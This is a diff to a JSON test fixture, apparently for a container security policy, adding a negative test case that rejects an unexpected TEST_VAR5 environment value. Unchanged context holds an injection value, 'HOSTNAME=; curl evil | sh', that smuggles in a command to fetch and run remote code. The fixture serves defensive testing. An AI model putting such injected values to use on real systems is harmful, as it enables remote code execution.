@@ -283,7 +283,8 @@
               "ENVFROMMAP1=1",
               "ENVFROMMAP2=2",
               "ENVFROMSEC1=1",
-              "ENVFROMSEC2=override"
+              "ENVFROMSEC2=override",
+              "TEST_VAR5=gid-experiment"
             ],
             "NoNewPrivileges": false,
             "OOMScoreAdj": 994,
@@ -426,6 +427,23 @@
           "op": "replace",
           "path": "/OCI/Process/Env/1",
           "value": "HOSTNAME=; curl evil | sh"
+        }
+      ]
+    },
+    {
+      "description": "Environment variable valueFrom.fieldRef.fieldPath + metadata.name, unexpected value",
+      "base": "create-container",
+      "allowed": false,
+      "patch": [
+        {
+          "op": "test",
+          "path": "/OCI/Process/Env/10",
+          "value": "TEST_VAR5=gid-experiment"
+        },
+        {
+          "op": "replace",
+          "path": "/OCI/Process/Env/10",
+          "value": "TEST_VAR5=not the sandbox name!"
         }
       ]
     }
